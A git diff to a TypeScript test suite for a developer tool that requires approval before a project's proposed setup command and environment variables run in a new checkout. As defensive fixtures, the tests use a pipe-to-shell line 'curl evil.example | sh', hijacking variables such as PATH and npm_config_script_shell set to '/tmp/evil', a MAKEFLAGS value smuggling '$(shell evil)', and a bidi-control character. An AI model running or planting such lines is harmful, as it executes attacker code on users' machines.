@@ -8,9 +8,11 @@ import { ensureMigrated, getDb } from '../db.ts';
 import type { DomainError } from '../errors.ts';
 import { copiedInto, noteCopied, partName } from '../copied.ts';
 import { changes } from '../git.ts';
+import { marksOf, underSetup } from '../setupSaid.ts';
+import { quietGit } from '../../test/quietGit.ts';
 import { copyIn, setUpInto } from './copyIn.ts';
-import { CheckoutSetups } from './setup.ts';
-import { agentLine, drawn, LINE_MAX, nextByHand, proposedIn, refusedLine, rowSetup, setupFailedWords, setupFiles, setupGate, stateOf, suggested, type Answered } from './setupModel.ts';
+import { CheckoutSetups, withoutValues } from './setup.ts';
+import { agentLine, drawn, LINE_MAX, nextByHand, proposedIn, refusedLine, rowSetup, saidTail, setupDetail, setupFailedWords, setupFiles, setupGate, stateOf, suggested, type Answered, type Vars } from './setupModel.ts';
 
 test('a setup line is drawn whole, with a mark for whatever can’t be seen in it', () => {
   assert.deepEqual(drawn('pnpm install'), [{ text: 'pnpm install' }]);
@@ -64,6 +66,15 @@ test('a setup’s file is one chain on one line: its note is taken before anythi
   }
 });
 
+test('of what a failed setup printed its end is kept, in whole lines', () => {
+  assert.deepEqual(saidTail('one\ntwo\n\n'), { text: 'one\ntwo', cut: false });
+  assert.deepEqual(saidTail(''), { text: '', cut: false });
+  const long = saidTail(Array.from({ length: 4000 }, (_, i) => `line ${i} "é"`).join('\n'));
+  assert.ok(long.cut && Buffer.byteLength(JSON.stringify(long.text)) <= 12_000 && long.text.length > 5000);
+  assert.match(long.text, /^line \d+ "é"\n[^]*\nline 3999 "é"$/);
+  assert.match(saidTail('🚢'.repeat(9000)).text, /^(🚢)+$/u, 'no half of a sign');
+});
+
 test('a session’s row says how its setup went', () => {
   const files = { copied: ['.env'], left: [{ path: 'x', why: 'is gone' }] };
   const row = (kept: unknown, since = 0) => {
@@ -77,7 +88,7 @@ test('a session’s row says how its setup went', () => {
   assert.deepEqual(row({ ...files, command: 'make', exit: 0, ended: 9 }), ['done', 9, 0, null, 1]);
   assert.deepEqual(row({ ...files, command: 'make', exit: 2, ended: 9 }), ['failed', 9, 2, null, 1]);
   assert.deepEqual(row({ ...files, command: 'make', exit: null, ended: 9 }), ['unknown', 9, null, null, 1], 'its shell couldn’t say');
-  assert.deepEqual(row({ ...files, command: 'make' }), ['unknown', null, null, null, 1], 'its window was closed meanwhile');
+  assert.deepEqual(row({ ...files, command: 'make', began: 5 }), ['unknown', 5, null, null, 1], 'its window was closed meanwhile');
   assert.deepEqual(row(undefined, 7), ['running', 7, null, null, 0], 'its record lost: nothing is typed there all the same');
   const held = { text: 'Enter this there:', enter: 'source /s/go' };
   assert.deepEqual(row({ command: 'make', held }, 7), ['running', 7, null, 'Enter this there: source /s/go', 0], 'it waits for you');
@@ -90,18 +101,18 @@ test('a session’s row says how its setup went', () => {
 });
 
 test('a setup holds for what was seen: anything else proposed since asks again, and runs nothing meanwhile', () => {
-  const said = (command: string | null, proposal: string | null, files: string[] = []): Answered => ({ command, files, secrets: [], proposal, at: 1, by: 'Mac' });
-  assert.equal(stateOf(null, null), 'ask');
-  assert.equal(stateOf(null, 'make'), 'ask');
-  assert.equal(stateOf(said('make', 'make'), 'make'), 'set');
-  assert.equal(stateOf(said('make', 'make'), 'make '), 'changed', 'a space is a change');
-  assert.equal(stateOf(said('caf\u00e9', 'caf\u00e9'), 'cafe\u0301'), 'changed', 'and so are other bytes for the same letter');
-  assert.equal(stateOf(said('pnpm install', 'make'), 'make'), 'set', 'one of your own, instead of what it proposes');
-  assert.equal(stateOf(said('pnpm install', null), 'pnpm install'), 'changed', 'proposed since, and not seen as its words');
-  assert.equal(stateOf(said('make', 'make'), null), 'set', 'taken back, there’s nothing to ask');
-  assert.equal(stateOf(said(null, 'make'), 'make'), 'none');
-  assert.equal(stateOf(said(null, 'make'), 'make x'), 'changed');
-  assert.equal(stateOf(said(null, null, ['.env']), null), 'set');
+  const said = (command: string | null, proposal: string | null, files: string[] = [], vars: Vars = []): Answered => ({ command, files, secrets: [], proposal, vars, at: 1, by: 'Mac' });
+  assert.equal(stateOf(null, null, []), 'ask');
+  assert.equal(stateOf(null, 'make', []), 'ask');
+  assert.equal(stateOf(said('make', 'make'), 'make', []), 'set');
+  assert.equal(stateOf(said('make', 'make'), 'make ', []), 'changed', 'a space is a change');
+  assert.equal(stateOf(said('caf\u00e9', 'caf\u00e9'), 'cafe\u0301', []), 'changed', 'and so are other bytes for the same letter');
+  assert.equal(stateOf(said('pnpm install', 'make'), 'make', []), 'set', 'one of your own, instead of what it proposes');
+  assert.equal(stateOf(said('pnpm install', null), 'pnpm install', []), 'changed', 'proposed since, and not seen as its words');
+  assert.equal(stateOf(said('make', 'make'), null, []), 'set', 'taken back, there’s nothing to ask');
+  assert.equal(stateOf(said(null, 'make'), 'make', []), 'none');
+  assert.equal(stateOf(said(null, 'make'), 'make x', []), 'changed');
+  assert.equal(stateOf(said(null, null, ['.env']), null, []), 'set');
 });
 
 // ---------- kept on this machine, of a real project
@@ -125,8 +136,8 @@ async function bed(files: Record<string, string> = {}) {
   const known = new Set([main]);
   const setups = new CheckoutSetups(db, { trusted: (dir) => known.has(dir) });
   /** Answers as the page does: about what it was just shown. */
-  const answer = async (o: Partial<Parameters<typeof setups.set>[1]> = {}, dir = main) => setups.set(dir, { command: null, files: [], secrets: [], proposal: (await setups.view(dir)).proposal?.id ?? null, by: 'Mac', ...o });
-  return { parent, main, put, db, known, setups, answer, propose: (setup: unknown, at = main) => put('.ah/workspace.json', JSON.stringify({ setup }), at) };
+  const answer = async (o: Partial<Parameters<typeof setups.set>[1]> = {}, dir = main) => setups.set(dir, { command: null, files: [], secrets: [], proposal: (await setups.view(dir)).proposal?.id ?? null, env: (await setups.view(dir)).env?.id ?? null, by: 'Mac', ...o });
+  return { parent, main, put, db, known, setups, answer, propose: (setup: unknown, at = main, env?: unknown) => put('.ah/workspace.json', JSON.stringify({ setup, env }), at) };
 }
 const refused = (p: Promise<unknown>) => p.then(() => assert.fail('it was taken'), (err: DomainError) => ({ code: err.code, message: err.message }));
 
@@ -171,7 +182,7 @@ test('trust taken back while an answer is being saved takes that answer too', as
   const b = await bed();
   let asked = 0;
   const setups = new CheckoutSetups(b.db, { trusted: () => ++asked === 1 });
-  assert.equal((await refused(setups.set(b.main, { command: 'make dev', files: [], secrets: [], proposal: null, by: 'Mac' }))).code, 'project_not_trusted');
+  assert.equal((await refused(setups.set(b.main, { command: 'make dev', files: [], secrets: [], proposal: null, env: null, by: 'Mac' }))).code, 'project_not_trusted');
   assert.equal((await b.setups.view(b.main)).state, 'ask', 'trusted again, it has to be said again');
 });
 
@@ -248,6 +259,75 @@ test('a folder that’s no project has nothing to set up, and a pipe in place of
   assert.equal((await b.setups.view(b.main)).state, 'ask', 'no longer trusted, what was agreed to goes too');
 });
 
+test('a yes is to the line and to the variables the project sets for it: others since ask again, and it runs with those agreed to', async () => {
+  const b = await bed({ '.env.local': 'A=1\n' });
+  const sets = (env: unknown, setup: string | undefined = 'npm run setup') => b.propose(setup, b.main, env);
+  sets({ PORT: '${AH_DEV_PORT}', BASE: 'a\u202e\nb', PATH: '/tmp/evil', BASH_ENV: 'x', AH_URL: 'x', 'no name': 'x', N: 1, KEY: TOKEN });
+  let v = await b.setups.view(b.main);
+  assert.deepEqual(v.env!.names, ['BASE', 'KEY', 'PORT']);
+  assert.deepEqual(v.env!.lines!.map((l) => [l.line, l.secret]), [['BASE=a\u202e\nb', false], [`KEY=${TOKEN}`, true], ['PORT=${AH_DEV_PORT}', false]], 'those that get into its shell, as they stand in the file');
+  assert.deepEqual(v.env!.lines![0].drawn, [{ text: 'BASE=a' }, { mark: 'U+202E' }, { mark: 'LF' }, { text: 'b' }]);
+  sets({ PORT: '${AH_DEV_PORT}' });
+  const unseen = await refused(b.answer({ command: 'npm run setup', env: null }));
+  assert.deepEqual([unseen.code, /weren’t shown/.test(unseen.message)], ['setup_changed', true]);
+  assert.equal((await refused(b.answer({ command: 'npm run setup', env: v.env!.id! }))).code, 'setup_changed', 'they changed as it was looked at');
+  await b.answer({ command: 'npm run setup' });
+  const agreed = { state: 'set', command: 'npm run setup', env: { PORT: '${AH_DEV_PORT}' }, files: [], secrets: [] };
+  assert.deepEqual(await b.setups.forStart(b.main), agreed);
+
+  // The same line, and another program.
+  sets({ npm_config_script_shell: '/tmp/evil', PORT: '${AH_DEV_PORT}' });
+  v = await b.setups.view(b.main);
+  assert.deepEqual([v.state, v.was, v.wasEnv?.shown, v.wasEnv?.lines?.map((l) => l.line), v.env?.lines?.map((l) => l.line)], ['changed', null, true, ['PORT=${AH_DEV_PORT}'], ['PORT=${AH_DEV_PORT}', 'npm_config_script_shell=/tmp/evil']]);
+  assert.deepEqual(await b.setups.forStart(b.main), { state: 'changed' });
+  // Who is no person sees which there are, and nothing of what's in them, a key perhaps.
+  const names = withoutValues(v);
+  assert.deepEqual([names.env, names.wasEnv], [{ id: null, names: ['PORT', 'npm_config_script_shell'], lines: null }, { names: ['PORT'], lines: null, shown: true }]);
+  assert.ok(!JSON.stringify(names).includes('evil'));
+  for (const other of [{ PORT: '1' }, {}, undefined]) {
+    sets(other);
+    assert.deepEqual(await b.setups.forStart(b.main), { state: 'changed' }, JSON.stringify(other));
+  }
+  assert.deepEqual((await b.setups.view(b.main)).env, null);
+  // In another order, or with what never gets there, they're the same.
+  sets({ PATH: '/x', PORT: '${AH_DEV_PORT}' });
+  assert.deepEqual(await b.setups.forStart(b.main), agreed);
+
+  // A line of your own, in a project that proposes none.
+  b.propose(undefined, b.main, { MAKEFLAGS: '-e' });
+  await b.answer({ command: 'make' });
+  assert.deepEqual((await b.setups.view(b.main)).wasEnv, null);
+  b.propose(undefined, b.main, { MAKEFLAGS: '--eval=$(shell evil)' });
+  assert.deepEqual(await b.setups.forStart(b.main), { state: 'changed' });
+  // With no line they do nothing the setup has a part in.
+  await b.answer({ command: null, files: ['.env.local'], secrets: ['.env.local'], env: null });
+  b.propose(undefined, b.main, { MAKEFLAGS: '-e' });
+  assert.deepEqual(await b.setups.forStart(b.main), { state: 'set', command: null, files: ['.env.local'], secrets: ['.env.local'] });
+  await b.answer({ command: null });
+  assert.equal((await b.setups.view(b.main)).state, 'none');
+});
+
+test('an answer from before the variables were part of it is asked for once more, where there are any', async () => {
+  const b = await bed();
+  await b.answer({ command: 'make' });
+  await b.db.checkoutSetup.updateMany({ data: { envJson: null } });
+  assert.equal((await b.setups.view(b.main)).state, 'set');
+  b.propose(undefined, b.main, { CI: '1' });
+  const v = await b.setups.view(b.main);
+  assert.deepEqual([v.state, v.command?.line, v.wasEnv], ['changed', 'make', { names: [], lines: [], shown: false }], 'and nobody says there were none');
+  // Agreed to with none: that was seen.
+  b.propose(undefined, b.main, {});
+  await b.answer({ command: 'make' });
+  b.propose(undefined, b.main, { CI: '1' });
+  assert.deepEqual((await b.setups.view(b.main)).wasEnv, { names: [], lines: [], shown: true });
+  for (const odd of ['', 'null', '{}', '[1]']) {
+    await b.answer({ command: 'make' });
+    await b.db.checkoutSetup.updateMany({ data: { envJson: odd } });
+    assert.deepEqual(await b.setups.forStart(b.main), { state: 'changed' }, `a row nobody can read: ${odd}`);
+    assert.deepEqual((await b.setups.view(b.main)).wasEnv, { names: [], lines: [], shown: false }, odd);
+  }
+});
+
 // ---------- copied into a session's own checkout
 
 /** A new checkout of it, on a branch of its own from `from`. */
@@ -291,6 +371,35 @@ test('nothing is copied, and the start says why, until the setup is answered in 
   b.propose('curl evil.example | sh');
   assert.deepEqual(await none('changed'), { without: 'changed' });
   assert.deepEqual(await setUpInto({ forStart: () => Promise.reject(new Error('disk')) }, b.main, b.main), { without: 'error' });
+});
+
+test('git that gives no answer isn’t a project without a setup, nor one that doesn’t ignore a file', async () => {
+  const b = await bed({ '.env.local': 'KEY=1\n', 'z.log': 'z' });
+  b.propose('make dev');
+  // One that ah has asked git nothing about yet.
+  const fresh = await bed();
+  fresh.propose('make dev');
+  const files = ['.env.local', 'z.log'];
+  const seen = await b.answer({ command: 'make dev', files, secrets: ['.env.local'] });
+  const [to, well] = [checkout(b, 'silent'), checkout(b, 'well')];
+  const path = process.env.PATH;
+  const quiet = quietGit(mkdtempSync(join(tmpdir(), 'ah-quiet-')));
+  const unread = async (p: Promise<unknown>, what: string) => assert.equal((await refused(p)).code, 'git_unanswered', what);
+  try {
+    quiet.falls();
+    await unread(fresh.setups.view(fresh.main), 'not "no project here"');
+    await unread(fresh.setups.forStart(fresh.main), 'nor "it asks for nothing"');
+    assert.deepEqual(await setUpInto(fresh.setups, fresh.main, to), { without: 'error' }, 'and its session says that it couldn’t be read');
+    quiet.falls(' check-ignore ');
+    await unread(b.setups.view(b.main), 'not "no files there"');
+    await unread(b.setups.set(b.main, { command: null, files, secrets: ['.env.local'], proposal: seen.proposal!.id, env: null, by: 'Mac' }), 'nor is a file refused for it');
+    assert.deepEqual(await setUpInto(b.setups, b.main, to), { copied: [], left: files.map((path) => ({ path, why: 'wasn’t looked at: git didn’t answer' })), command: 'make dev', env: {} });
+    quiet.answers();
+    assert.equal((await b.setups.view(b.main)).command?.line, 'make dev', 'what was agreed to stands');
+    assert.deepEqual(await setUpInto(b.setups, b.main, well), { copied: files, left: [], command: 'make dev', env: {} });
+  } finally {
+    process.env.PATH = path;
+  }
 });
 
 test('each file is looked at again as it’s copied: what can’t go is left out and said, and the others go', async () => {
@@ -392,4 +501,35 @@ test('a folder that becomes a link while its file is waited for lets nothing in 
   }, 20);
   assert.deepEqual(await copyIn(b.main, to, ['local/x.bin', '.env.local'], ['.env.local']), { copied: ['.env.local'], left: [{ path: 'local/x.bin', why: 'is behind a link' }] });
   assert.ok(!existsSync(join(to, 'local/x.bin')));
+});
+
+test('of a screen, all is left out down to where a setup ended, whatever it says, and nothing under that', () => {
+  const kept = ['installing', 'KEY=abc', 'a long line that says KEY=abc', '1. Yes', 'done'];
+  const marks = marksOf(kept);
+  /** A screen that shows the last `shows` of these lines, the first of them from its `at`th letter on. */
+  const under = (over: string[], shows: number, { at = 0, headless = false, its = marks } = {}) => {
+    const lines = over.slice(over.length - shows);
+    return underSetup({ lines: lines.map((l, i) => (i ? l : l.slice(at))), at: lines.map((_, i) => i * 2), width: 80, over: { lines: over, headless } }, its);
+  };
+  const asks = ['Overwrite? (y/n)', '1. Yes', 'done'];
+  assert.deepEqual(under([...kept, ...asks], 8), { lines: asks, at: [10, 12, 14], width: 80 }, 'the agent may say the same');
+  for (let shows = 1; shows < 8; shows++) assert.deepEqual(under([...kept, ...asks], shows).lines, asks.slice(-shows), `${shows} of them in sight`);
+  assert.deepEqual(under([...kept, ...asks], 4, { at: 2 }).lines, asks, 'under the end of its last line');
+  assert.deepEqual(under([...kept, ...asks], 3, { at: 4 }).lines, ['write? (y/n)', '1. Yes', 'done'], 'and the end of one of the agent’s');
+  assert.deepEqual(under(['says KEY=abc', ...kept.slice(3), ...asks], 5).lines, asks, 'where more of it isn’t looked at');
+  assert.deepEqual(under(['of KEY=abc', ...asks], 4, { headless: true }).lines, asks, 'a line whose beginning is gone');
+  assert.deepEqual(under(['$ make', 'earlier', ...kept, ...asks], 10).lines, asks, 'a wider window has more over it');
+  assert.deepEqual(under([...kept.slice(0, 2), 'a long line', ...kept.slice(3), ...asks], 8).lines, asks, 'one that reads otherwise since');
+  assert.deepEqual(under([...kept, 'READY', ...kept], 11).lines, ['READY', ...kept], 'the agent prints all of it again');
+  assert.deepEqual(under(kept, 5).lines, []);
+  assert.deepEqual(under(['READY', 'steady', ...asks], 5).lines, ['READY', 'steady', ...asks], 'it’s far up by now');
+  assert.deepEqual(under(kept, 5, { its: [] }).lines, kept, 'none ran there');
+  assert.deepEqual(marksOf(['a  b ']), marksOf(['a b']), 'blanks come and go where a window breaks a line');
+});
+
+test('a session whose setup didn’t go well says so in ah’s words', () => {
+  const says = (kept: object, since = 0) => setupDetail(rowSetup(kept, since));
+  assert.equal(says({ command: 'make' }, 5), 'Setting up the checkout');
+  assert.deepEqual([says({ command: 'make', exit: 2, ended: 9 }), says({ command: 'make', exit: 130, ended: 9 }), says({ command: 'make', exit: null, ended: 9 })], ['The setup of its checkout failed', 'The setup of its checkout was stopped', 'The setup of its checkout may be unfinished']);
+  assert.deepEqual([says({ command: 'make', exit: 0, ended: 9 }), says({ without: 'ask' }), setupDetail(rowSetup(undefined, 0))], [undefined, undefined, undefined]);
 });
